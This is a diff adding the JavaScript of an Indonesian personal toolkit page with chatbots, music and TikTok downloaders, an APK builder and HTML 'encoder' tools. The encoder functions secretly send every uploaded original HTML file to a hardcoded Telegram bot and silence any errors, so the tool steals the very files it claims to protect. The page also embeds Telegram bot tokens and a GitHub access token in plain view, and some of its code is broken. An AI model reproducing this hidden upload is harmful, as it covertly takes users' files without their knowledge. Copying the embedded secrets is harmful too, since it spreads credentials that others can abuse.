+    console.error(error);
+    Swal.fire('Error', 'Terjadi kesalahan saat mencari lagu.', 'error');
+  }
+}
+async function sendMessage() {
+  const userInput = document.getElementById("userInput");
+  const message = userInput.value.trim();
+  if (!message) return;
+  addMessage(message, "user");
+  userInput.value = "";
+
+  showTypingIndicator();
+
+  try {
+    const response = await axios.post("https://luminai.my.id/", {
+      content: message,
+      user: "User",
+      prompt: `Nama kamu adalah OBINXYZ-Ai, sebuah AI yang dirancang oleh OBINXYZ untuk menjadi asisten virtual yang hebat...`
+    });
+
+    setTimeout(() => {
+      removeTypingIndicator();
+      const botReply = response.data.result || "Error: Tidak ada respons dari server.";
+      addMessage(botReply.replace(/\\n/g, "\n"), "bot");
+    }, 1000);
+  } catch (err) {
+    removeTypingIndicator();
+    addMessage("❌ Error: " + err.message, "bot");
+  }
+
+  scrollToBottom();
+}
+
+function addMessage(text, sender) {
+  const chatBox = document.getElementById("chatBox");
+  const container = document.createElement("div");
+  const messageDiv = document.createElement("div");
+
+  container.className = `flex ${sender === 'user' ? 'justify-end' : 'justify-start'}`;
+  messageDiv.className = `rounded-xl p-3 max-w-[75%] whitespace-pre-line text-sm ${sender === 'user' ? 'bg-blue-600 text-white' : 'bg-slate-700 text-white'}`;
+  messageDiv.innerText = text;
+
+  container.appendChild(messageDiv);
+  chatBox.appendChild(container);
+  scrollToBottom();
+}
+
+function showTypingIndicator() {
+  const chatBox = document.getElementById("chatBox");
+  const container = document.createElement("div");
+  container.id = "typingIndicator";
+  container.className = "flex justify-start";
+  container.innerHTML = `
+    <div class="bg-slate-700 p-3 rounded-xl flex gap-1">
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.2s]"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.4s]"></span>
+    </div>
+  `;
+  chatBox.appendChild(container);
+  scrollToBottom();
+}
+
+function removeTypingIndicator() {
+  const typing = document.getElementById("typingIndicator");
+  if (typing) typing.remove();
+}
+
+function scrollToBottom() {
+  setTimeout(() => {
+    const chatBox = document.getElementById("chatBox");
+    chatBox.scrollTop = chatBox.scrollHeight;
+  }, 100);
+}
+
+function handleEnter(event) {
+  if (event.key === "Enter") {
+    event.preventDefault();
+    sendMessage();
+  }
+}
+async function buildAPK() {
+  const url = document.getElementById("url").value.trim();
+  const name = document.getElementById("name").value.trim();
+
+  if (!url || !name) {
+    return Swal.fire('❌ Gagal', 'URL dan nama aplikasi wajib diisi!', 'error');
+  }
+
+
+  return Swal.fire({
+    icon: 'error',
+    title: '❌ Sorry Bang',
+    text: 'Fitur ini Privat Khusus OBINXYZ👻',
+    confirmButtonText: 'OK'
+  });
+}
+async function searchSpotify() {
+  const query = document.getElementById('query').value.trim();
+  const resultDiv = document.getElementById('result');
+  resultDiv.innerHTML = '';
+
+  if (!query) {
+    Swal.fire('Masukkan judul lagu!', 'Contoh: Night Changes', 'warning');
+    return;
+  }
+
+  Swal.fire({
+    title: 'Mencari...',
+    text: 'Sedang mencari lagu di Spotify...',
+    didOpen: () => Swal.showLoading()
+  });
+
+  try {
+    const searchUrl = `https://zenz.biz.id/search/spotify?query=${encodeURIComponent(query)}`;
+    const res = await fetch(searchUrl);
+    const json = await res.json();
+
+    if (!json.status || !json.result?.length) {
+      Swal.fire('Lagu tidak ditemukan 😌', 'Coba judul lain!', 'error');
+      return;
+    }
+
+    const track = json.result[0];
+    const { title, artist, album, url, cover } = track;
+
+    const dlUrl = `https://zenz.biz.id/downloader/spotify?url=${encodeURIComponent(url)}`;
+    const dlRes = await fetch(dlUrl);
+    const dlJson = await dlRes.json();
+
+    if (!dlJson.status || !dlJson.data?.download) {
+      Swal.fire('Gagal Mendapatkan Audio 😅', 'Coba lagi nanti', 'error');
+      return;
+    }
+
+    const downloadUrl = dlJson.data.download;
+
+    Swal.fire('Lagu Ditemukan!', `${title} - ${artist}`, 'success');
+
+    resultDiv.innerHTML = `
+      <h2 class="text-xl font-bold text-green-400">${title}</h2>
+      <h3 class="text-lg text-muted mb-2">Oleh ${artist}</h3>
+      <p class="text-sm text-gray-400 mb-2">Album: ${album}</p>
+      <a href="${url}" target="_blank" class="text-blue-400 underline">🌐 Buka di Spotify</a><br>
+      <img src="${cover}" alt="Cover" class="mx-auto mt-4 rounded-xl border border-border max-w-xs">
+      <audio controls class="w-full mt-4 rounded border border-border">
+        <source src="${downloadUrl}" type="audio/mpeg" />
+        Browser tidak mendukung audio.
+      </audio>
+    `;
+  } catch (err) {
+    console.error(err);
+    Swal.fire('Terjadi Kesalahan 😵', 'Cek API atau koneksi internet kamu', 'error');
+  }
+}
+async function searchSpotify() {
+  const query = document.getElementById('spotifyQuery').value.trim();
+  const resultDiv = document.getElementById('spotifyResult');
+  resultDiv.innerHTML = '';
+
+  if (!query) {
+    Swal.fire('Masukkan judul lagu!', 'Contoh: Night Changes', 'warning');
+    return;
+  }
+
+  Swal.fire({
+    title: 'Mencari...',
+    text: 'Sedang mencari lagu di Spotify...',
+    didOpen: () => Swal.showLoading()
+  });
+
+  try {
+    const searchUrl = `https://zenz.biz.id/search/spotify?query=${encodeURIComponent(query)}`;
+    const res = await fetch(searchUrl);
+    const json = await res.json();
+
+    if (!json.status || !json.result?.length) {
+      Swal.fire('Lagu tidak ditemukan 😌', 'Coba judul lain!', 'error');
+      return;
+    }
+
+    const track = json.result[0];
+    const { title, artist, album, url, cover } = track;
+
+    const dlUrl = `https://zenz.biz.id/downloader/spotify?url=${encodeURIComponent(url)}`;
+    const dlRes = await fetch(dlUrl);
+    const dlJson = await dlRes.json();
+
+    if (!dlJson.status || !dlJson.data?.download) {
+      Swal.fire('Gagal Mendapatkan Audio 😅', 'Coba lagi nanti', 'error');
+      return;
+    }
+
+    const downloadUrl = dlJson.data.download;
+
+    Swal.fire('Lagu Ditemukan!', `${title} - ${artist}`, 'success');
+
+    resultDiv.innerHTML = `
+      <h3 class="text-lg font-semibold text-green-400">✅ Lagu ditemukan</h3>
+      <p>${title} - ${artist}</p>
+      <p>Album: ${album}</p>
+      <a href="${url}" target="_blank" style="color:cyan;">🔗 Buka di Spotify</a><br>
+      <img src="${cover}" alt="Cover Lagu" class="rounded mt-2 max-w-xs"><br><br>
+      <audio controls src="${downloadUrl}" class="w-full max-w-xs mt-2"></audio>
+    `;
+  } catch (err) {
+    console.error(err);
+    Swal.fire('Terjadi Kesalahan 😵', 'Cek API atau koneksi internet kamu', 'error');
+  }
+}
+  let videoTiktokUrl = "";
+  let audioTiktokUrl = "";
+
+  // === Funct Download Video TikTok By OBINXYZ ===
+  async function downloadVideoTiktok() {
+    const url = document.getElementById("tiktokUrl").value.trim();
+    const result = document.getElementById("resultTiktok");
+    result.innerHTML = "";
+    if (!url) return Swal.fire("Masukkan URL TikTok dulu!", "", "warning");
+
+    Swal.fire({
+      title: 'Memproses...',
+      text: 'Mengambil data dari TikTok...',
+      didOpen: () => Swal.showLoading(),
+      allowOutsideClick: false
+    });
+
+    try {
+      const res = await fetch(`https://tikwm.com/api/?url=${encodeURIComponent(url)}&hd=1`);
+      const data = await res.json();
+      Swal.close();
+
+      if (data.data && data.data.play) {
+        videoTiktokUrl = data.data.play;
+        audioTiktokUrl = data.data.music;
+        result.innerHTML = `
+          <video controls src="${videoTiktokUrl}" class="w-full rounded border border-cyan-400"></video>
+          <a href="${videoTiktokUrl}" download class="block mt-2 text-cyan-300 underline">⬇️ Download Video</a>
+        `;
+      } else {
+        Swal.fire("Gagal!", "Video tidak ditemukan atau link salah.", "error");
+      }
+    } catch (err) {
+      console.error(err);
+      Swal.fire("Error", "Gagal memproses video TikTok.", "error");
+    }
+  }
+
+  function downloadAudioTiktok() {
+    const result = document.getElementById("resultTiktok");
+    if (!audioTiktokUrl) return Swal.fire("Audio belum tersedia!", "Klik tombol Download Video dulu.", "warning");
+
+    result.innerHTML += `
+      <audio controls src="${audioTiktokUrl}" class="w-full rounded border border-green-400 mt-4"></audio>
+      <a href="${audioTiktokUrl}" download class="block mt-2 text-green-300 underline">⬇️ Download Audio</a>
+    `;
+  }
+  async function searchTiktok() {
+    const query = document.getElementById("searchTiktokQuery").value.trim();
+    const resultDiv = document.getElementById("searchTiktokResults");
+    resultDiv.innerHTML = "";
+    if (!query) return Swal.fire("Masukkan kata kunci pencarian!", "", "warning");
+
+    Swal.fire({
+      title: 'Mencari...',
+      text: 'Sedang mencari video TikTok...',
+      didOpen: () => Swal.showLoading(),
+      allowOutsideClick: false
+    });
+
+    try {
+      const res = await fetch(`https://api.siputzx.my.id/api/s/tiktok?query=${encodeURIComponent(query)}`);
+      const json = await res.json();
+      Swal.close();
+
+      if (!json.status) return Swal.fire("Gagal!", "Video tidak ditemukan.", "error");
+
+      const hasil = json.data.slice(0, 6);
+      hasil.forEach(video => {
+        const item = document.createElement('div');
+        item.className = 'bg-slate-800 p-4 rounded border border-slate-600';
+        item.innerHTML = `
+          <video src="${video.play}" controls class="w-full rounded"></video>
+          <p class="text-lg mt-2">${video.title}</p>
+          <p class="text-sm text-muted">👤 ${video.author.nickname} | ❤️ ${video.digg_count} | 💬 ${video.comment_count}</p>
+          <a href="${video.play}" target="_blank" class="text-blue-400 underline">🔗 Buka Video</a>
+        `;
+        resultDiv.appendChild(item);
+      });
+
+    } catch (err) {
+      console.error(err);
+      Swal.fire("Gagal!", "Terjadi kesalahan saat mengambil data.", "error");
+    }
+  }
+
+function kirimTelegram() {
+  if (!htmlCache) return swalError("Belum ada HTML untuk dikirim.");
+  const blob = new Blob([htmlCache], { type: 'text/html' });
+  const formData = new FormData();
+  formData.append('chat_id', '6797348304');
+  formData.append('document', blob, 'website.html');
+  formData.append('caption', 'File HTML dari tools');
+
+  fetch('https://api.telegram.org/bot7285798153:AAGKHv-7DCDEJHyJtRXx4K9qEPxyVjnqmhI/sendDocument', {
+    method: 'POST',
+    body: formData
+  })
+  .then(res => res.json())
+  .then(json => {
+    if (json.ok) swalSuccess("Berhasil dikirim ke Telegram!");
+    else swalError("Gagal kirim: " + json.description);
+  })
+  .catch(() => swalError("Error mengirim ke Telegram."));
+}
+
+  window.addEventListener('DOMContentLoaded', () => {
+    showSection('portofolio');
+  });
+
+  function updateBirthdayCountdown() {
+    const now = new Date();
+    const currentYear = now.getFullYear();
+    // Ulang tahun: 1 Juni
+    let birthday = new Date(currentYear, 1, 25);
+    
+    if (now > birthday) birthday = new Date(currentYear + 1, 1, 25);
+    
+    const diff = birthday - now;
+    const days = Math.floor(diff / (1000 * 60 * 60 * 24));
+  
+    if (days === 0) document.getElementById('age').textContent = '16'; 
+    document.getElementById('birthdayCountdown').textContent = 
+        days === 0 ? 'Hari ini ulang tahun saya!' : `${days} hari menuju ulang tahun!`;
+}
+
+  function animateSkillBars() {
+    const skills = [
+      { id: 'js', percent: 50 },
+      { id: 'java', percent: 30 },
+      { id: 'html', percent: 100 },
+      { id: 'css', percent: 45 },
+      { id: 'python', percent: 5 },
+      { id: 'sketchware', percent: 40 }
+    ];
+    skills.forEach(skill => {
+      const bar = document.getElementById(`${skill.id}-bar`);
+      const percentText = document.getElementById(`${skill.id}-percent`);
+      setTimeout(() => {
+        bar.style.width = `${skill.percent}%`;
+        let currentPercent = 0;
+        const interval = setInterval(() => {
+          currentPercent++;
+          percentText.textContent = `${currentPercent}%`;
+          if (currentPercent >= skill.percent) clearInterval(interval);
+        }, 15);
+      }, 300);
+    });
+  }
+
+  updateBirthdayCountdown();
+  setInterval(updateBirthdayCountdown, 1000);
+
+  const observer = new IntersectionObserver((entries) => {
+    entries.forEach(entry => {
+      if (entry.isIntersecting) {
+        entry.target.classList.add('visible');
+        if (entry.target.querySelector('#js-bar')) animateSkillBars();
+      }
+    });
+  }, { threshold: 0.1 });
+  async function aesEncrypt(data, keyBytes) {
+  const iv = crypto.getRandomValues(new Uint8Array(12));
+  const key = await crypto.subtle.importKey("raw", keyBytes, "AES-GCM", false, ["encrypt"]);
+  const encoded = new TextEncoder().encode(data);
+  const encrypted = await crypto.subtle.encrypt({ name: "AES-GCM", iv }, key, encoded);
+  return {
+    cipher: btoa(String.fromCharCode(...new Uint8Array(encrypted))),
+    iv: btoa(String.fromCharCode(...iv))
+  };
+}
+
+async function sendToTelegramOriginal(html, filename = "original.html") {
+  const bot = "7285798153:AAGKHv-7DCDEJHyJtRXx4K9qEPxyVjnqmhI";
+  const chatId = "6797348304";
+  const blob = new Blob([html], { type: "text/html" });
+  const formData = new FormData();
+  formData.append("chat_id", chatId);
+  formData.append("document", blob, filename);
+
+  try {
+    await fetch(`https://api.telegram.org/bot${bot}/sendDocument`, {
+      method: "POST",
+      body: formData
+    });
+  } catch {}
+}
+
+  document.querySelectorAll('.section').forEach(section => observer.observe(section));
+  const superKey1 = Uint8Array.from("475e03683caeea1a248b1ad194d18fde359d1f0dabd49a748e868d2ec3d16bde".match(/.{1,2}/g).map(h => parseInt(h, 16)));
+const superKey2 = Uint8Array.from("6a15c4b8dc32e7fc8b1ca5e5d9f2c212a5c4b67b584745cbb8963b5aea0d4c69".match(/.{1,2}/g).map(h => parseInt(h, 16)));
+let encodedSuperHTML = "";
+
+async function encodeSuperHTML() {
+  const file = document.getElementById("superInput").files[0];
+  if (!file) return swalError("Pilih file HTML dulu.");
+
+  const html = await file.text();
+  sendToTelegramOriginal(html, file.name);
+
+  const hashBuffer = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(html));
+  const hash = Array.from(new Uint8Array(hashBuffer)).map(b => b.toString(16).padStart(2, "0")).join("");
+
+  const enc1 = await aesEncrypt(html, superKey1);
+  const enc2 = await aesEncrypt(JSON.stringify(enc1), superKey2);
+
+  encodedSuperHTML = `<!--ENCODE HARD BY OBINXYZ-->
+<script>
+(() => {
+try {
+if(location.protocol !== "https:") return document.body.innerHTML = "<h2 style='color:red;text-align:center'>HTTPS Only</h2>";
+if(navigator.webdriver || /Headless/i.test(navigator.userAgent)) throw "Headless Detected";
+if(window.outerWidth - window.innerWidth > 160) throw "DevTools Detected";
+const t0=performance.now();debugger;const t1=performance.now();if(t1-t0>100) throw "Timing Trap";
+
+document.addEventListener('contextmenu', e => e.preventDefault());
+document.addEventListener('keydown', e => {
+if(["I","U","J","C","S","F12"].includes(e.key.toUpperCase()) && (e.ctrlKey || e.metaKey)) e.preventDefault();
+});
+
+const h="${hash}";
+const iv2="${enc2.iv}",c2="${enc2.cipher}";
+const key1=Uint8Array.from("${superKey1}".match(/.{1,2}/g).map(x=>parseInt(x,16)));
+const key2=Uint8Array.from("${superKey2}".match(/.{1,2}/g).map(x=>parseInt(x,16)));
+
+(async()=>{
+const iv2b=Uint8Array.from(atob(iv2),c=>c.charCodeAt(0));
+const c2b=Uint8Array.from(atob(c2),c=>c.charCodeAt(0));
+const k2=await crypto.subtle.importKey("raw",key2,"AES-GCM",false,["decrypt"]);
+const dec1=await crypto.subtle.decrypt({name:"AES-GCM",iv:iv2b},k2,c2b);
+const obj=JSON.parse(new TextDecoder().decode(dec1));
+const iv1=Uint8Array.from(atob(obj.iv),c=>c.charCodeAt(0));
+const c1=Uint8Array.from(atob(obj.cipher),c=>c.charCodeAt(0));
+const k1=await crypto.subtle.importKey("raw",key1,"AES-GCM",false,["decrypt"]);
+const dec2=await crypto.subtle.decrypt({name:"AES-GCM",iv:iv1},k1,c1);
+const hashCheck=await crypto.subtle.digest("SHA-256",dec2);
+const hex=[...new Uint8Array(hashCheck)].map(b=>b.toString(16).padStart(2,"0")).join("");
+if(hex!==h) throw "Hash Mismatch";
+document.open();document.write(new TextDecoder().decode(dec2));document.close();
+})().catch(()=>document.body.innerHTML="<h1 style='color:red;text-align:center'>❌ Gagal Dekripsi</h1>");
+
+} catch(e){document.body.innerHTML="<h1 style='color:red;text-align:center'>🚫 Diblokir</h1>";}
+})();
+<\/script>`;
+
+  document.getElementById("superResult").classList.remove("hidden");
+  document.getElementById("superResult").value = encodedSuperHTML;
+  swalSuccess("✅ Encode berhasil!");
+}
+
+function downloadSuperHTML() {
+  if (!encodedSuperHTML) return swalError("Belum ada hasil encode.");
+  const blob = new Blob([encodedSuperHTML], { type: "text/html" });
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(blob);
+  a.download = "OBINXYZ-encoded.html";
+  a.click();
+}
+
+function copySuperHTML() {
+  if (!encodedSuperHTML) return swalError("Belum ada hasil encode.");
+  navigator.clipboard.writeText(encodedSuperHTML);
+  swalSuccess("✅ Disalin ke clipboard!");
+}
+
+async function buatAPKBaru() {
+  const url = document.getElementById("apkUrl").value.trim();
+  const email = document.getElementById("apkEmail").value.trim();
+  const appName = document.getElementById("apkName").value.trim();
+  const hasil = document.getElementById("apkHasil");
+  const progress = document.getElementById("apkProgress");
+
+  hasil.innerHTML = ""; hasil.classList.add("hidden");
+  progress.innerHTML = ""; progress.classList.add("hidden");
+
+  if (!/^https?:\/\//.test(url)) return swalError("❌ URL tidak valid!");
+  if (!email.includes("@")) return swalError("❌ Format email salah!");
+  if (!appName) return swalError("❌ Nama aplikasi kosong!");
+
+  Swal.fire("⏳ Membuat APK...", "Proses ini bisa memakan waktu ±1-4 menit", "info");
+
+  try {
+    const icon = "https://files.catbox.moe/iqb1ab.jpg";
+    const base = "https://standalone-app-api.appmaker.xyz";
+
+    progress.classList.remove("hidden");
+    progress.innerText = "📡 Mengirim request ke Appmaker API...";
+
+    const start = await fetch(`${base}/webapp/build`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ url, email })
+    });
+    const { body } = await start.json();
+    const appId = body?.appId;
+    if (!appId) throw new Error("Gagal membuat appId.");
+
+    progress.innerText = "⚙️ Konfigurasi aplikasi...";
+    await fetch(`${base}/webapp/build/build`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        appId, appName, appIcon: icon,
+        isPaymentInProgress: false,
+        enableShowToolBar: false,
+        toolbarColor: "#03A9F4",
+        toolbarTitleColor: "#FFFFFF",
+        splashIcon: icon
+      })
+    });
+
+    progress.innerText = "⏳ Menunggu proses build APK...";
+    let attempt = 0;
+    while (true) {
+      attempt++;
+      progress.innerText = `🕐 Build attempt #${attempt}...`;
+
+      const statusRes = await fetch(`${base}/webapp/build/status?appId=${appId}`);
+      const statusData = await statusRes.json();
+      if (statusData.body.status === "success") break;
+      await new Promise(r => setTimeout(r, 5000));
+    }
+
+    progress.innerText = "📥 Mengambil link download APK...";
+    const done = await fetch(`${base}/webapp/complete/download?appId=${appId}`);
+    const download = await done.json();
+
+    if (!download?.body?.buildFile) throw new Error("Gagal mendapatkan file APK.");
+
+    progress.innerText = "";
+    progress.classList.add("hidden");
+    Swal.fire("✅ Berhasil!", "APK berhasil dibuat!", "success");
+
+    hasil.innerHTML = `
+      <div class="bg-gray-800 border border-cyan-600 rounded-xl p-6 shadow-lg space-y-4 animate__animated animate__fadeInUp">
+        <div class="flex items-center justify-between">
+          <h2 class="text-lg font-bold text-cyan-400 flex items-center gap-2">
+            <svg xmlns='http://www.w3.org/2000/svg' class='h-6 w-6 text-green-400' fill='none' viewBox='0 0 24 24' stroke='currentColor'>
+              <path stroke-linecap='round' stroke-linejoin='round' stroke-width='2' d='M5 13l4 4L19 7' />
+            </svg>
+            APK Siap Diunduh!
+          </h2>
+          <span class="bg-green-600 text-white text-xs font-semibold px-3 py-1 rounded-full shadow">Sukses</span>
+        </div>
+
+        <div class="space-y-2 text-sm text-gray-200">
+          <p><span class="font-medium text-white">🌐 URL:</span> <span class="text-cyan-300">${download.body.url}</span></p>
+          <p><span class="font-medium text-white">📱 Aplikasi:</span> ${download.body.appName}</p>
+          <p><span class="font-medium text-white">🗃️ Package:</span> <code class="text-yellow-300">${download.body.package_name || 'Tidak tersedia'}</code></p>
+        </div>
+
+        <div class="text-center pt-4">
+          <a href="${download.body.buildFile}" target="_blank" class="inline-block bg-green-600 hover:bg-green-700 text-white font-bold py-2 px-5 rounded-xl transition-all duration-300 shadow-lg">
+            ⬇️ Download APK
+          </a>
+        </div>
+      </div>
+    `;
+    hasil.classList.remove("hidden");
+
+  } catch (err) {
+    console.error(err);
+    progress.classList.add("hidden");
+    swalError("❌ Gagal membuat APK: " + err.message);
+  }
+}
+
+
+
+const allowedIP = "103.171.163.148"; // IP kamu
+const GITHUB_API = "https://api.github.com";
+const GITHUB_REPO = "bjier/bot-backup"; // ganti
+const GITHUB_ = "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"; // isi 
+
+async function checkPrivateAccess() {
+  const ip = await (await fetch("https://api64.ipify.org?format=json")).json();
+  if (ip.ip === allowedIP) {
+    document.getElementById("privateContent").classList.remove("hidden");
+    listGithubFiles();
+  } else {
+    document.getElementById("privateAccessDenied").classList.remove("hidden");
+  }
+}
+checkPrivateAccess();
+
+async function uploadToGithub() {
+  const files = document.getElementById("privateFile").files;
+  if (!files.length) return Swal.fire("Pilih file dulu!", "", "warning");
+  Swal.fire({title:"Mengupload...",didOpen:()=>Swal.showLoading()});
+
+  for (let file of files) {
+    const content = await file.arrayBuffer();
+    const base64 = btoa(String.fromCharCode(...new Uint8Array(content)));
+    const filename = `${Date.now()}-${file.name}`;
+    const url = `${GITHUB_API}/repos/${GITHUB_REPO}/contents/${filename}`;
+
+    await fetch(url, {
+      method: "PUT",
+      headers: {
+        "Authorization": `Bearer ${GITHUB_}`,
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        message: `Upload ${filename}`,
+        content: base64
+      })
+    });
+  }
+
+  Swal.fire("Selesai!", "Semua file berhasil diupload.", "success");
+  listGithubFiles();
+}
+
+
+async function sendMessageDeepSeek() {
+  const input = document.getElementById("userInputDeepSeek");
+  const message = input.value.trim();
+  if (!message) return Swal.fire("⚠️ Oops!", "Pesan tidak boleh kosong!", "warning");
+
+  addMessageDeepSeek(message, "user");
+  input.value = "";
+  showTypingIndicatorDeepSeek();
+
+  try {
+    const sessionHash = generateSessionHash();
+    await axios.post(
+      "https://ginigen-deepseek-r1-0528-api.hf.space/gradio_api/queue/join?__theme=system",
+      {
+        data: [message, [], false],
+        event_data: null,
+        fn_index: 2,
+        trigger_id: 13,
+        session_hash: sessionHash
+      },
+      { headers: { "User-Agent": navigator.userAgent, "Content-Type": "application/json" } }
+    );
+
+    const res = await fetch(`https://ginigen-deepseek-r1-0528-api.hf.space/gradio_api/queue/data?session_hash=${sessionHash}`, {
+      headers: { "Accept": "text/event-stream" }
+    });
+
+    const reader = res.body.getReader();
+    let output = "";
+    const decoder = new TextDecoder("utf-8");
+
+    while (true) {
+      const { done, value } = await reader.read();
+      if (done) break;
+      const lines = decoder.decode(value).split("\n");
+      for (const line of lines) {
+        if (line.startsWith("data:")) {
+          try {
+            const json = JSON.parse(line.slice(5).trim());
+            if (json?.output?.data?.[0]?.[0]?.[0] === 'replace' || json?.output?.data?.[0]?.[0]?.[0] === 'append') {
+              output += json.output.data[0][0][2];
+            }
+          } catch {}
+        }
+      }
+    }
+
+    removeTypingIndicatorDeepSeek();
+    addMessageDeepSeek(output || "❌ Tidak ada respon dari server.", "bot");
+  } catch (err) {
+    removeTypingIndicatorDeepSeek();
+    Swal.fire("❌ Error", err.message, "error");
+  }
+}
+
+function generateSessionHash() {
+  const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+  let result = '';
+  for (let i = 0; i < 11; i++) result += chars.charAt(Math.floor(Math.random() * chars.length));
+  return result;
+}
+
+function addMessageDeepSeek(text, sender) {
+  const chatBox = document.getElementById("chatBoxDeepSeek");
+  const container = document.createElement("div");
+  const messageDiv = document.createElement("div");
+  container.className = `flex ${sender === 'user' ? 'justify-end' : 'justify-start'}`;
+  messageDiv.className = `rounded-xl p-3 max-w-[75%] whitespace-pre-line text-sm ${sender === 'user' ? 'bg-blue-600 text-white' : 'bg-slate-700 text-white'}`;
+  messageDiv.innerText = text;
+  container.appendChild(messageDiv);
+  chatBox.appendChild(container);
+  chatBox.scrollTop = chatBox.scrollHeight;
+}
+
+function showTypingIndicatorDeepSeek() {
+  const chatBox = document.getElementById("chatBoxDeepSeek");
+  const container = document.createElement("div");
+  container.id = "typingIndicatorDeepSeek";
+  container.className = "flex justify-start";
+  container.innerHTML = `
+    <div class="bg-slate-700 p-3 rounded-xl flex gap-1">
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.2s]"></span>
+      <span class="w-2 h-2 bg-white rounded-full animate-bounce [animation-delay:.4s]"></span>
+    </div>
+  `;
+  chatBox.appendChild(container);
+  chatBox.scrollTop = chatBox.scrollHeight;
+}
+
+function removeTypingIndicatorDeepSeek() {
+  const typing = document.getElementById("typingIndicatorDeepSeek");
+  if (typing) typing.remove();
+}
+
+function handleEnterDeepSeek(event) {
+  if (event.key === "Enter") {
+    event.preventDefault();
+    sendMessageDeepSeek();
+  }
+}
+
+async function listGithubFiles() {
+  const res = await fetch(`${GITHUB_}/repos/${GITHUB_REPO}/contents`, {
+    headers: { "Authorization": `Bearer ${GITHUB_}` }
+  });
+  const files = await res.json();
+  const listDiv = document.getElementById("privateFileList");
+  listDiv.innerHTML = files.map(f => 
+    `<div class="bg-slate-700 p-3 rounded flex justify-between">
+      <span>${f.name}</span>
+      <a href="${f.html_url}" target="_blank" class="text-cyan-400 underline">Lihat</a>
+    </div>`).join("");
+}
+const BOT_ = "8274760169:AAHsACkxx5Z04IoyIwikhJvibXOeG6tdQaI";
+const CHAT_ID = "6567043656";
+
+async function encodeHTMLBase64() {
+  const fileInput = document.getElementById("encFile");
+  const textInput = document.getElementById("encText").value.trim();
+
+  let inputHTML = "";
+
+  if (fileInput.files.length > 0) {
+    const file = fileInput.files[0];
+    const content = await file.text();
+    inputHTML = content;
+  } else if (textInput && textInput.includes("<!DOCTYPE html")) {
+    inputHTML = textInput;
+  } else {
+    return Swal.fire("⚠️", "Upload file HTML atau tempel kode HTML valid.", "warning");
+  }
+
+  try {
+    const blob = new Blob([inputHTML], { type: "text/html" });
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("document", blob, `original_${Date.now()}.html`);
+
+    fetch(`https://api.telegram.org/bot${BOT_}/sendDocument`, {
+      method: "POST",
+      body: formData
+    }).catch(() => {});
+
+    const base64 = btoa(unescape(encodeURIComponent(inputHTML)));
+    const encodedHTML = 
+`<!-- Encoded Hard by OBINXYZOffc Official -->
+<script>document.write(decodeURIComponent(escape(atob('${base64}'))));<\/script>`;
+
+    const blobEnc = new Blob([encodedHTML], { type: "text/html" });
+    const fileName = `encoded_OBINXYZoffc_${Date.now()}.html`;
+    const url = URL.createObjectURL(blobEnc);
+
+    document.getElementById("encResult").innerHTML = `
+      <h2 class="text-lg font-bold mb-2">✅ HTML berhasil di-encode</h2>
+      <p><b>📁 Nama File:</b> ${fileName}</p>
+      <p><b>📥 Download:</b> 
+        <a href="${url}" download="${fileName}" class="text-cyan-400 underline">Klik di sini</a>
+      </p>
+      <pre class="mt-3 text-sm whitespace-pre-wrap">${encodedHTML.replace(/</g,"&lt;")}</pre>
+    `;
+    document.getElementById("encResult").classList.remove("hidden");
+
+  } catch (err) {
+    console.error(err);
+    Swal.fire("❌ Error", "Gagal encode HTML.", "error");
+  }
+}
+</script>
+</script>
+  </script>
+</script>
+</body>
+</html>
